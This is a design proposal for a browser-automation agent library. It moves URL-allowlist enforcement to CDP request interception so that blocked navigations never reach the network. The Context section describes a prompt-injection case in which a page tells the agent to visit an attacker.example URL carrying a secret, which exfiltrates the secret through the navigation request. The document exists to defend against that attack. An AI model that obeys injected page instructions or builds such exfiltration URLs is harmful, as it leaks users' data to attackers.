@@ -1,0 +1,266 @@
+# Design: Enforce the URL policy before the request leaves the browser
+
+| | |
+|---|---|
+| Status | Proposed, before implementation |
+| Date | 2026-11-23 |
+| Component | `browser_use/browser/watchdogs/security_watchdog.py`, `browser_use/browser/session.py`, `browser_use/browser/profile.py` |
+| Related | Upstream #5099 (allowed_domains bypass via `javascript:` and `chrome://`), #5293 (governance layer: URL allowlisting), Misuse Case 1 and trust-boundary crossing 4 in `docs/trust-boundaries.md` |
+
+## Context
+
+`BrowserProfile` has three settings that restrict where the browser may go: `allowed_domains`,
+`prohibited_domains` and `block_ip_addresses`. All three are enforced by `SecurityWatchdog`. Users
+reasonably read them as "the browser will not contact anything outside this list". That is not what
+they do today.
+
+I measured it with two local HTTP servers, one on an allowed host (`localhost`) and one on a
+disallowed host (`127.0.0.1`), with `allowed_domains=['localhost']`, headless Chrome, on commit
+`67b3e09d0`:
+
+| Scenario | Request reached the disallowed server? | What the session did afterwards |
+|---|---|---|
+| Agent `navigate` to the disallowed URL | **Yes** | Raised `ValueError` after the page had loaded |
+| Click on a link to the disallowed URL | **Yes** | **Nothing.** The tab stayed on the disallowed page |
+| Allowed page answers `302` to the disallowed URL | **Yes** | **Nothing.** No error, and the tab stayed on the disallowed page |
+
+Three separate causes produce these results:
+
+1. **Ordering.** `bubus` runs handlers for one event serially, in registration order
+   (`parallel_handlers=False` by default). `BrowserSession` registers its own
+   `on_NavigateToUrlEvent` in `_register_session_event_handlers()`, which runs from the constructor.
+   `SecurityWatchdog` attaches later, in `attach_all_watchdogs()` during `BrowserStartEvent`. So the
+   session performs the whole navigation, including waiting for the page to load, before the
+   security handler runs. Its docstring says "before navigation starts", but in practice it runs
+   after the page has loaded.
+2. **Coverage.** Only agent-initiated navigation goes through `NavigateToUrlEvent`. A click, a
+   form submission, `window.location = ...` in page script, or a redirect never produces that
+   event, so the pre-navigation check never sees them.
+3. **The redirect check checks the wrong URL.** `on_NavigationCompleteEvent` is documented as
+   catching redirects, but `BrowserSession.on_NavigateToUrlEvent` fills
+   `NavigationCompleteEvent.url` with the URL it *requested*, not the URL the tab ended on. A
+   redirect from an allowed URL is therefore checked against the allowed URL and passes.
+
+The consequence is the one in Misuse Case 1. A page tells the agent to visit
+`https://attacker.example/?d=<secret>`, and the secret arrives in the attacker's access log whether or
+not the session blocks the page afterwards. The control limits what the agent reads, not what the
+browser sends.
+
+## Decision
+
+Enforce the policy at the network layer, inside Chrome, using CDP request interception
+(`Fetch.enable` and `Fetch.requestPaused`). Keep a cheap pre-check in front of agent navigation for
+URLs that never become network requests.
+
+Concretely:
+
+- When a session has a URL policy (any of `allowed_domains`, `prohibited_domains`,
+  `block_ip_addresses`), `SecurityWatchdog` enables `Fetch` once on the browser-level CDP client
+  with the pattern `{urlPattern: '*', resourceType: 'Document', requestStage: 'Request'}`.
+- For each paused request it applies the existing `_is_url_allowed()` and either continues the
+  request or fails it with `errorReason: 'BlockedByClient'`. Policy logic is not duplicated, and the
+  A7 domain-boundary fix applies automatically.
+- Agent navigation is checked **before** the session issues `Page.navigate`. This gives the agent a
+  clear error message without touching the network, and it covers schemes that `Fetch` never sees
+  (`javascript:`, `chrome://`).
+- A blocked request is reported with the existing `BrowserErrorEvent(error_type='NavigationBlocked')`,
+  so code that already listens for it keeps working.
+- New `BrowserProfile` field: `intercept_navigation_requests: bool = True`. Setting it to `False`
+  restores the old after-the-fact behaviour exactly.
+
+## Acceptance criteria
+
+With a policy that disallows host D:
+
+1. Agent navigation to D: the D server receives **zero** requests, and the agent gets an error
+   naming the URL and the policy.
+2. A click, form submission or script navigation to D from an allowed page: zero requests reach D,
+   and the tab does not end on D.
+3. An allowed URL that redirects to D: zero requests reach D.
+4. A new tab or popup opened to D, by the agent or by the page: zero requests reach D.
+5. Navigation to allowed hosts behaves exactly as before, including subresources (images, scripts,
+   XHR) on allowed pages.
+6. `intercept_navigation_requests=False`: behaviour is identical to the current release.
+7. Sessions with no URL policy do not enable `Fetch` and pay no cost.
+8. Sessions using an authenticated proxy still authenticate.
+9. The full existing `tests/ci` suite passes.
+
+## What this deliberately will not do
+
+- **Subresources are not filtered.** Images, scripts, XHR and fetch from an allowed page to other
+  hosts are untouched. Allowed sites routinely load from CDNs. Filtering them would break real
+  pages, and it would be a separate feature (an egress firewall), not a fix to navigation policy.
+- **Iframes are not filtered.** Chrome intercepts subframe documents too, but only main-frame
+  requests are judged against the policy (see Assumption A2). An allowed page that embeds a video or
+  a payment iframe keeps working. The agent cannot navigate an iframe directly, so this does not
+  reopen the exfiltration path in Misuse Case 1.
+- **It does not stop exfiltration by an allowed page.** If an allowed site is compromised, it can
+  send data anywhere with `fetch()`. The policy governs where the browser *navigates*, not what an
+  allowed origin does.
+- **It does not fix `NavigationCompleteEvent.url`.** That field reporting the requested URL is a
+  separate defect with many consumers. Interception makes the redirect case safe without depending
+  on it. It is recorded here, not fixed here.
+- **No new policy syntax.** Pattern matching stays exactly as `_is_url_allowed()` defines it.
+
+## Alternatives considered
+
+### A. Reorder the handlers so the security check runs first (rejected as the whole fix, kept as one part)
+
+Make `SecurityWatchdog.on_NavigateToUrlEvent` run before the session's handler, or have the session
+consult the policy at the top of its own handler. This is a few lines of code and fixes row 1 of the
+table above.
+
+It was rejected as the whole solution because it fixes only that row. Clicks, script navigation,
+redirects and popups never produce a `NavigateToUrlEvent`. The check would still be in the wrong
+place for three of the four ways a browser actually gets to a URL. It is kept as the pre-check,
+because it is the only layer that sees `javascript:` and `chrome://` URLs and can return a useful
+message to the agent.
+
+### B. Check in `Tools`, before each navigation action is dispatched (rejected)
+
+Validate in `navigate`, `search`, `go_back` and `switch` before they emit events. Rejected for the
+same coverage reason as A, plus duplication: the check would be repeated per action, and every
+future action that causes navigation would need to remember it. It also places a security policy in
+the action layer, which knows nothing about the browser's own navigations.
+
+### C. Chrome command-line flags or a proxy (rejected)
+
+Chrome has no built-in URL allow-list flag for normal sessions. Enterprise `URLBlocklist` and
+`URLAllowlist` policies exist, but they need policy files or the registry and cannot be applied
+per session. A local filtering proxy would work at the network layer, but it adds a process and a
+port, it conflicts with users' own `proxy` settings, and HTTPS hosts would need a CONNECT-level
+filter. Both move enforcement out of the codebase, where it can no longer reuse `_is_url_allowed()`.
+
+### D. Intercept every request type, not just documents (rejected)
+
+Simpler code, because there is no resource-type pattern, but every image, script and XHR would round
+trip to Python. That is a large latency cost on heavy pages, and it would block subresources, which
+the non-goals rule out. Restricting the CDP pattern to `resourceType: 'Document'` means Chrome only
+pauses navigations.
+
+## Where it sits in the architecture
+
+The change is inside the **Browser layer** of `docs/architecture.md`. It moves the check on
+trust-boundary crossing 4 (Chrome to website) from after the request to before it.
+
+```mermaid
+flowchart TD
+    AG["Agent"] --> TO["Tools"]
+    TO --> BS["BrowserSession<br/>(session.py)"]
+    BS --> WD["SecurityWatchdog<br/>CHANGED: owns Fetch interception"]
+    BS -. "Page.navigate" .-> CDP["Chrome over CDP"]
+    WD -. "Fetch.enable / requestPaused<br/>NEW" .-> CDP
+    CDP -- "crossing 4: only requests the policy allows" --> WEB(("Websites"))
+
+    style WD fill:#fde68a,stroke:#b45309
+    style CDP fill:#fde68a,stroke:#b45309
+```
+
+The same marking goes on the logical architecture diagram on the wiki: the `watchdogs/` box gains a
+direct edge to `cdp-use`, labelled as request interception.
+
+## Existing code that has to change, and what that says about coupling
+
+| File | Change | Why |
+|---|---|---|
+| `browser/watchdogs/security_watchdog.py` | Enable `Fetch` on `BrowserConnectedEvent` and handle `requestPaused`. Make `on_NavigateToUrlEvent` effective by running before the session navigates | Information Expert: this class already owns the policy |
+| `browser/session.py` | Let the security check run before `Page.navigate`. Stop `_setup_proxy_auth()` from continuing every paused request when interception is active | See below |
+| `browser/profile.py` | Add `intercept_navigation_requests` | Public opt-out |
+| `docs/` (customization docs) | Document the new field and the changed timing | Project expects config to be documented |
+
+The coupling this exposes:
+
+- **Handler order is an implicit contract.** The security of the whole navigation path depends on
+  the order in which `__init__` and `on_BrowserStartEvent` happen to register handlers. Nothing
+  states or tests that order. A watchdog that must veto an event has no way to say so. The bus only
+  offers serial execution in registration order.
+- **`Fetch` is shared global state with no owner.** CDP allows one `Fetch` configuration per CDP
+  session. `_setup_proxy_auth()` already calls `Fetch.enable` and registers a `requestPaused`
+  handler that continues *every* paused request. A second interceptor would race it: whichever
+  `continueRequest` or `failRequest` arrives first wins. Two features that have nothing to do with
+  each other, proxy credentials and URL policy, are coupled through one CDP domain. This is the
+  change to existing code I am least comfortable with.
+- **The redirect check depends on a field that does not mean what its name says.** It is a
+  temporal-coupling and naming problem in `NavigationCompleteEvent`.
+
+## GRASP principles and patterns
+
+- **Information Expert.** `SecurityWatchdog` already holds the policy and `_is_url_allowed()`, so
+  the network-level decision goes there, not into `session.py`.
+- **Protected Variations.** The decision function stays a pure `url -> bool`. Where the request
+  comes from (event pre-check or `Fetch`) is a variation point wrapped around it, so future sources
+  (for example, workers) can be added without changing the policy.
+- **Observer.** Blocking is published as the existing `BrowserErrorEvent` on the bus, so the agent
+  and any user code learn about it without the watchdog knowing who listens.
+- **Pure Fabrication, deliberately avoided for now.** The clean fix for the `Fetch` ownership
+  problem is a small "request interception" service that owns `Fetch` and lets several clients
+  (proxy auth, URL policy) register decisions. That would be the design I would choose on a clean
+  slate. It means moving proxy-auth code that I have no tests for, so this change only stops the two
+  handlers from fighting, and records the service as follow-up work.
+- **Project style constraint.** `CLAUDE.md` says "All CDP client management lives in
+  `browser_use/browser/session.py`", yet five watchdogs already register their own CDP listeners.
+  This design follows the existing practice (the watchdog registers its own listener), not the
+  sentence in the guide, and says so in the PR.
+
+## Security implications
+
+In the vocabulary of `docs/threat-model.md` and `docs/trust-boundaries.md`:
+
+- **Crossing 4 (Chrome to website)** moves from "validated after the request is issued" to
+  "validated before the request is issued" for every top-level navigation. This is the purpose of
+  the change, and it mitigates Misuse Case 1 (exfiltrate data in a blocked URL).
+- **No new entry point.** The feature adds no listener, port or input. It consumes CDP events from
+  Chrome over the existing crossing 3 connection.
+- **No new asset is exposed.** The `requestPaused` payload contains the URL and headers, which are
+  only used in memory and are not logged beyond the URL already logged today.
+- **Failure mode.** If `Fetch.enable` fails, for example on a remote browser that refuses it, the
+  watchdog logs a warning and the session falls back to the current after-the-fact checks. It does
+  not fail open to no checks at all. If deciding about a single request raises, that request is
+  **blocked** (fail closed).
+- **Availability.** If the Python side stops answering paused requests, navigations hang. This is a
+  new failure mode. Every paused request must be resolved on every path, including exceptions, and
+  that is tested.
+- **What remains open.** Subresource and iframe egress from pages (see non-goals). Crossing 3 (no
+  authentication on CDP) is unchanged.
+
+## Backward compatibility
+
+- **Users without a URL policy:** no change at all. `Fetch` is not enabled.
+- **Users with a policy:** a disallowed page now **never loads**, instead of loading and then being
+  replaced with `about:blank`. Navigation that the agent requested still ends in a `NavigationBlocked`
+  `BrowserErrorEvent`, as before. Clicks and redirects that were silently allowed before are now
+  blocked. That is a behaviour change, but it is the behaviour the setting always claimed to have.
+- **Callers of `on_NavigateToUrlEvent`:** the same `ValueError` text is raised for blocked
+  agent navigation.
+- **Authenticated proxies:** proxy authentication keeps working (acceptance criterion 8). This is
+  the riskiest compatibility path, because it shares the `Fetch` domain.
+- **Opt-out:** `intercept_navigation_requests=False` restores the previous behaviour exactly.
+- **Data:** no persisted format changes.
+
+## Assumptions to verify while building
+
+| # | Assumption | Status |
+|---|---|---|
+| A1 | One `Fetch.enable` on the browser-level client (no `session_id`) pauses top-level document requests from every tab, including tabs created later | **Verified** in a spike: a tab created after enabling was paused and failed, and the server saw zero requests |
+| A2 | A main-frame request can be told apart from an iframe request in `requestPaused` (expected: `frameId` equals the page's target id) | Unverified |
+| A3 | Each redirect hop pauses again at the `Request` stage, so a `302` to a disallowed host is caught | Unverified |
+| A4 | Browser-level interception and the proxy-auth target-level `Fetch.enable` can coexist without a request being paused twice | Unverified, and the most likely to force a design change |
+| A5 | The agent's real click action, not just a script `click()`, reaches the disallowed host today | Unverified (the spike used a script click) |
+
+If any of these turn out false, the revision and what it taught me will be recorded below, not
+edited out.
+
+## Test plan
+
+- **Unit:** the paused-request decision, covering allowed, disallowed, iframe, and the case where
+  the policy raises, all resolving every request; the profile field default and opt-out; the
+  pre-check ordering against a real `BrowserSession` and event bus.
+- **System**, real headless Chrome with two `pytest-httpserver` instances (allowed and disallowed
+  host): one test per acceptance criterion 1 to 4, each asserting that the disallowed server's
+  request log is **empty**. That is an objective measure of "the request did not leave". There are
+  also regression tests for criteria 5 to 7.
+- **Existing suite:** `uv run pytest -vxs tests/ci`.
+
+## Revisions
+
+_None yet._
